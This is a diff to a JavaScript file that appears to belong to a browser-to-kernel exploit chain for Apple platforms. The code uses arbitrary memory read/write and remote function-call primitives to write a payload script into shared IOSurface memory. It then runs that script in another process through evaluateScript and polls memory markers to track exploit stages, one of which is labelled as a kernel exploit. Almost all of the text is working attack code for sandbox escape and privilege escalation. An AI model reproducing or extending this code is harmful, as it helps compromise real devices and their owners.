@@ -8016,101 +8016,166 @@
 
     // Convert pe_main.js to UTF-8 using TextEncoder, write bytes directly to IOSurface
     let full_code = getJS('pe_main.js').replace(/[^\x00-\x7f]/g, function(c) { if (c === '—') return '--'; return '?'; });
-    LOG(`[MPD] pe_main.js full size: ${full_code.length} chars`);
+    LOG(`[MPD] pe_main.js raw size: ${full_code.length} chars`);
+    // Strip IIFE wrapper to enable JSC lazy compilation (function declarations → top-level)
+    if (full_code.startsWith('(() => {\n')) { full_code = full_code.substring(9); }
+    if (full_code.endsWith('\n})();')) { full_code = full_code.substring(0, full_code.length - 6); }
+    LOG(`[MPD] pe_main.js after IIFE strip: ${full_code.length} chars`);
 
-    // Use TextEncoder to get proper UTF-8 bytes
-    let te = new TextEncoder();
-    let code_bytes = te.encode(full_code);
-    LOG(`[MPD] UTF-8 encoded: ${code_bytes.length} bytes`);
-
-    // Write UTF-8 bytes to IOSurface at offset 0x40000
-    let code_offset = 0x40000n;
-    let code_len = BigInt(code_bytes.length);
-    // Copy UTF-8 bytes directly into fast_scratchpad_u8 (WebContent IOSurface mapping)
-    // Then gpu_fcall(MEMCPY) to copy within GPU IOSurface mapping to target offset
-    let write_offset = 0;
-    let chunk_size = 0x40000n; // 256KB per chunk
-    while (write_offset < code_bytes.length) {
-      let sz = BigInt(Math.min(code_bytes.length - write_offset, Number(chunk_size)));
-      // Copy chunk into scratchpad TypedArray (WebContent-side IOSurface write)
-      for (let i = 0; i < Number(sz); i++) {
-        fast_scratchpad_u8[i] = code_bytes[write_offset + i];
-      }
-      // gpu_fcall to copy from scratchpad to target offset within IOSurface
-      gpu_fcall(MEMCPY, surface_address + code_offset + BigInt(write_offset), fast_scratchpad, sz);
-      write_offset += Number(sz);
+    // --- Segmented evaluateScript approach ---
+    // After stripping IIFE, JSC lazy-compiles function declarations → fast parse
+    // Loading order: modules FIRST (synchronous), then pe_main (nowait+poll), then entry (sync)
+    function strip_iife(code) {
+      let s = code;
+      if (s.startsWith('(() => {\n')) { s = s.substring(9); }
+      if (s.endsWith('\n})();')) { s = s.substring(0, s.length - 6); }
+      return s;
     }
-    // Write null terminator
-    uwrite8(surface_address + code_offset + code_len, 0n);
-    LOG(`[MPD] pe_main.js UTF-8 written to IOSurface at 0x40000 (${code_len} bytes + null)`);
-
-    // Verify first 8 bytes (should be "(() => {" in UTF-8)
-    let verify_local = uread64(surface_address + code_offset);
-    LOG(`[MPD] IOSurface local verify: first8=${verify_local.hex()} (expect 0x7b203e3d20292828 = "(() => {")`);
-
-    // Create CFString directly from IOSurface remote address (MPD reads shared memory)
-    let code_remote_addr = surface_address_remote + code_offset;
-    let pe_main_cfstr = mpd_fcall(CFSTRINGCREATEWITHBYTES, kCFAllocatorDefault, code_remote_addr, code_len, kCFStringEncodingUTF8, 0n);
-    LOG(`[MPD] pe_main CFString: ${pe_main_cfstr.hex()}`);
-
-    // Verify CFString length
+    function split_module_segments(code, maxBytes) {
+      let lines = code.split('\n');
+      let segs = [];
+      let cur = '';
+      let curBytes = 0;
+      for (let i = 0; i < lines.length; i++) {
+        let line = lines[i];
+        let lineBytes = line.length + 1;
+        let isModuleBoundary = line.includes('globalThis.__webpack_modules__[');
+        if (curBytes + lineBytes > maxBytes && curBytes > 0 && isModuleBoundary) {
+          segs.push(cur);
+          cur = '';
+          curBytes = 0;
+        }
+        cur += line + '\n';
+        curBytes += lineBytes;
+      }
+      if (cur.length > 0) segs.push(cur);
+      return segs;
+    }
     let CFSTRINGGETLENGTH = func_resolve("CFStringGetLength");
-    let cfstr_char_count = mpd_fcall(CFSTRINGGETLENGTH, pe_main_cfstr);
-    LOG(`[MPD] CFStringGetLength: ${cfstr_char_count} (expect ~${full_code.length})`);
+    function eval_code_on_mpd(code_str, label, offset) {
+      let te2 = new TextEncoder();
+      let bytes = te2.encode(code_str);
+      let byteLen = BigInt(bytes.length);
+      let woff = 0;
+      while (woff < bytes.length) {
+        let sz = BigInt(Math.min(bytes.length - woff, Number(chunk_size)));
+        for (let i = 0; i < Number(sz); i++) fast_scratchpad_u8[i] = bytes[woff + i];
+        gpu_fcall(MEMCPY, surface_address + offset + BigInt(woff), fast_scratchpad, sz);
+        woff += Number(sz);
+      }
+      uwrite8(surface_address + offset + byteLen, 0n);
+      let remote = surface_address_remote + offset;
+      let cfstr = mpd_fcall(CFSTRINGCREATEWITHBYTES, kCFAllocatorDefault, remote, byteLen, kCFStringEncodingUTF8, 0n);
+      let lenCheck = mpd_fcall(CFSTRINGGETLENGTH, cfstr);
+      LOG(`[MPD] SEG-EVAL: ${label} ${bytes.length}B CFStrLen=${lenCheck}`);
+      if (lenCheck === 0xdeadn || lenCheck === 0n) {
+        LOG(`[MPD] SEG-EVAL: CFString FAILED for ${label}, skipping`);
+        return false;
+      }
+      mpd_evaluateScript(ctx, cfstr);
+      LOG(`[MPD] SEG-EVAL: ${label} done`);
+      return true;
+    }
 
-    // Evaluate pe_main.js (120s timeout — JSC needs time to parse 297KB)
-    let ev_start = Date.now();
-    let ev_result = mpd_evaluateScript_long(ctx, pe_main_cfstr, 120000n);
-    let ev_elapsed = Date.now() - ev_start;
-    LOG(`[MPD] pe_main.js evaluateScript: result=${ev_result.hex()} in ${ev_elapsed}ms`);
+    let eval_base = 0x40000n;
+    let chunk_size = 0x40000n;
 
-    // Check pe_main markers
-    let pe_marker = uread64(surface_address + 0x3F00n);
-    let pe_marker1 = uread64(surface_address + 0x3F08n);
-    LOG(`[MPD] pe_main IOSurface: [0x3F00]=${pe_marker.hex()} [0x3F08]=${pe_marker1.hex()}`);
-
-    // Load modules via same IOSurface approach
-    LOG("[MPD] DIRECT-EVAL: loading pe_main modules via evaluateScript...");
-    let pe_main_files = ['pe_main_modules_1.js', 'pe_main_modules_2.js', 'pe_main_modules_3.js', 'pe_main_entry.js'];
-    let mod_offset = code_offset + code_len + 0x1000n; // leave some gap
-    for (let fi = 0; fi < pe_main_files.length; fi++) {
-      let chunk_code = getJS(pe_main_files[fi]).replace(/[^\x00-\x7f]/g, function(c) {
+    // Step 1: Load modules BEFORE pe_main (synchronous, just webpack registrations)
+    LOG("[MPD] SEG-EVAL: loading webpack modules...");
+    let mod_files = ['pe_main_modules_1.js', 'pe_main_modules_2.js', 'pe_main_modules_3.js'];
+    for (let fi = 0; fi < mod_files.length; fi++) {
+      let raw_mod = getJS(mod_files[fi]).replace(/[^\x00-\x7f]/g, function(c) {
         if (c === '—') return '--';
         return '?';
       });
-      let mod_bytes = te.encode(chunk_code);
-      let mod_len = BigInt(mod_bytes.length);
-      // Write module UTF-8 bytes via scratchpad (same approach as pe_main)
-      let m_write_off = 0;
-      while (m_write_off < mod_bytes.length) {
-        let m_sz = BigInt(Math.min(mod_bytes.length - m_write_off, Number(chunk_size)));
-        for (let i = 0; i < Number(m_sz); i++) {
-          fast_scratchpad_u8[i] = mod_bytes[m_write_off + i];
-        }
-        gpu_fcall(MEMCPY, surface_address + mod_offset + BigInt(m_write_off), fast_scratchpad, m_sz);
-        m_write_off += Number(m_sz);
+      let stripped = strip_iife(raw_mod);
+      LOG(`[MPD] SEG-EVAL: ${mod_files[fi]} ${raw_mod.length}→${stripped.length} chars (IIFE stripped)`);
+      let mod_segs = split_module_segments(stripped, 25000);
+      LOG(`[MPD] SEG-EVAL: ${mod_files[fi]} split into ${mod_segs.length} segments`);
+      for (let msi = 0; msi < mod_segs.length; msi++) {
+        eval_code_on_mpd(mod_segs[msi], `${mod_files[fi]}[${msi}]`, eval_base);
       }
-      uwrite8(surface_address + mod_offset + mod_len, 0n);
-      let mod_remote = surface_address_remote + mod_offset;
-      let mod_cfstr = mpd_fcall(CFSTRINGCREATEWITHBYTES, kCFAllocatorDefault, mod_remote, mod_len, kCFStringEncodingUTF8, 0n);
-      let mod_len_check = mpd_fcall(CFSTRINGGETLENGTH, mod_cfstr);
-      LOG(`[MPD] DIRECT-EVAL: file ${fi} (${pe_main_files[fi]}) ${chunk_code.length} chars, UTF-8=${mod_bytes.length} bytes, CFStrLen=${mod_len_check}`);
-      let evStart2 = Date.now();
-      let ev_result2 = mpd_evaluateScript_long(ctx, mod_cfstr, 120000n);
-      let evElapsed2 = Date.now() - evStart2;
-      LOG(`[MPD] DIRECT-EVAL: file ${fi} returned ${ev_result2.hex()} in ${evElapsed2}ms`);
-      mod_offset += mod_len + 0x1000n;
     }
-    // After direct evaluateScript, read IOSurface markers from pe_main execution
+
+    // Step 2: Evaluate pe_main (IIFE stripped, nowait + poll)
+    let te = new TextEncoder();
+    let code_bytes = te.encode(full_code);
+    LOG(`[MPD] pe_main UTF-8 encoded: ${code_bytes.length} bytes`);
+    let code_len = BigInt(code_bytes.length);
+    let code_offset = eval_base;
+    let write_offset = 0;
+    while (write_offset < code_bytes.length) {
+      let sz = BigInt(Math.min(code_bytes.length - write_offset, Number(chunk_size)));
+      for (let i = 0; i < Number(sz); i++) fast_scratchpad_u8[i] = code_bytes[write_offset + i];
+      gpu_fcall(MEMCPY, surface_address + code_offset + BigInt(write_offset), fast_scratchpad, sz);
+      write_offset += Number(sz);
+    }
+    uwrite8(surface_address + code_offset + code_len, 0n);
+    LOG(`[MPD] pe_main written to IOSurface at 0x${code_offset.toString(16)} (${code_len} bytes)`);
+
+    let code_remote_addr = surface_address_remote + code_offset;
+    let pe_main_cfstr = mpd_fcall(CFSTRINGCREATEWITHBYTES, kCFAllocatorDefault, code_remote_addr, code_len, kCFStringEncodingUTF8, 0n);
+    LOG(`[MPD] pe_main CFString: ${pe_main_cfstr.hex()}`);
+    let cfstr_char_count = mpd_fcall(CFSTRINGGETLENGTH, pe_main_cfstr);
+    LOG(`[MPD] CFStringGetLength: ${cfstr_char_count} (expect ~${full_code.length})`);
+
+    // Use nowait + poll: pe_main may take a long time to execute (kernel exploit)
+    LOG("[MPD] pe_main evaluateScript (nowait + poll)...");
+    mpd_evaluateScript_nowait(ctx, pe_main_cfstr);
+
+    // Poll markers every 2s for up to 120s (read-only, no fcall interference)
+    let poll_start = Date.now();
+    let pe_marker0 = 0n;
+    let pe_marker1 = 0n;
+    let last_log_time = poll_start;
+    while (Date.now() - poll_start < 120000) {
+      let pm0 = uread64(surface_address + 0x3F00n);
+      let pm1 = uread64(surface_address + 0x3F08n);
+      let elapsed = Date.now() - poll_start;
+      // Log every 10s or when marker changes
+      if (elapsed - (last_log_time - poll_start) > 10000 || pm0 !== pe_marker0) {
+        LOG(`[MPD] pe_main poll ${elapsed}ms: [0x3F00]=${pm0.hex()} [0x3F08]=${pm1.hex()}`);
+        pe_marker0 = pm0;
+        pe_marker1 = pm1;
+        last_log_time = Date.now();
+      }
+      // Check for terminal states
+      if (pm0 === 0x4141414141414141n || pm0 === 0x4242424242424242n || // AAAA/BBBB
+          pm0 === 0x4343434343434343n || pm0 === 0x4444444444444444n || // CCCC/DDDD
+          pm0 === 0x4552524f52454545n || pm0 === 0x534547444f4e45n) {   // EERROR/SEGDONE
+        LOG(`[MPD] pe_main reached terminal state: [0x3F00]=${pm0.hex()}`);
+        pe_marker0 = pm0;
+        pe_marker1 = pm1;
+        break;
+      }
+      // Busy wait 2s
+      let waitStart = Date.now();
+      while (Date.now() - waitStart < 2000) {}
+    }
+    pe_marker0 = uread64(surface_address + 0x3F00n);
+    pe_marker1 = uread64(surface_address + 0x3F08n);
+    LOG(`[MPD] pe_main final: [0x3F00]=${pe_marker0.hex()} [0x3F08]=${pe_marker1.hex()} elapsed=${Date.now()-poll_start}ms`);
+
+    // Step 3: Load entry (synchronous, after pe_main completes)
+    LOG("[MPD] SEG-EVAL: loading pe_main_entry...");
+    let entry_raw = getJS('pe_main_entry.js').replace(/[^\x00-\x7f]/g, function(c) {
+      if (c === '—') return '--';
+      return '?';
+    });
+    let entry_stripped = strip_iife(entry_raw);
+    LOG(`[MPD] SEG-EVAL: pe_main_entry.js ${entry_raw.length}→${entry_stripped.length} chars`);
+    eval_code_on_mpd(entry_stripped, 'pe_main_entry', eval_base);
+    // After entry, read final markers
     uwrite64(surface_address + 0x3F10n, 0x4643414c4c454e44n); // "FCALLEND"
     LOG("[MPD] sbx1 wrote FCALLEND marker to IOSurface[0x3F10]");
-    let pe_marker0 = uread64(surface_address + 0x3F00n);
+    pe_marker0 = uread64(surface_address + 0x3F00n);
     pe_marker1 = uread64(surface_address + 0x3F08n);
     let pe_marker_sbx1 = uread64(surface_address + 0x3F10n);
     LOG(`[MPD] pe_main IOSurface markers: [0x3F00]=${pe_marker0.hex()} [0x3F08]=${pe_marker1.hex()} [0x3F10(sbx1)]=${pe_marker_sbx1.hex()}`);
     let fob_markers0 = mpd_read64(new_func_offsets_buffer + 0x3F00n);
     let fob_markers1 = mpd_read64(new_func_offsets_buffer + 0x3F08n);
     LOG(`[MPD] pe_main func_offsets markers: [0x3F00]=${fob_markers0.hex()} [0x3F08]=${fob_markers1.hex()}`);
+    // Post-entry: additional polling if pe_main is still running
     // Poll markers every 10s if pe_main is still running (any non-terminal state)
     let is_running = pe_marker0 === 0x4c4f414445523100n || pe_marker0 === 0x4c4f414445523200n || pe_marker0 === 0x5345473130303030n ||
       pe_marker0 === 0x5050505050505050n || pe_marker0 === 0x4141414141414141n ||
@@ -8118,11 +8183,11 @@
     if (is_running) {
       LOG("[MPD] pe_main still running, polling markers every 10s...");
       for (let poll = 1; poll <= 36; poll++) {
-        let pollStart = Date.now();
-        while (Date.now() - pollStart < 10000) { /* sleep 10s */ }
+        let pStart = Date.now();
+        while (Date.now() - pStart < 10000) { /* sleep 10s */ }
         let pm0 = uread64(surface_address + 0x3F00n);
         let pm1 = uread64(surface_address + 0x3F08n);
-        let elapsed = Date.now() - evStart;
+        let elapsed = Date.now() - poll_start;
         LOG(`[MPD] poll ${poll*10}s: [0x3F00]=${pm0.hex()} [0x3F08]=${pm1.hex()} elapsed=${elapsed}ms`);
         if (pm0 === 0x4343434343434343n || pm0 === 0x4444444444444444n || pm0 === 0x4c4f414445523300n || pm0 === 0x534547444f4e45n) {
           LOG("[MPD] Bundle/eval complete detected at offset 0x3F00, stopping poll");
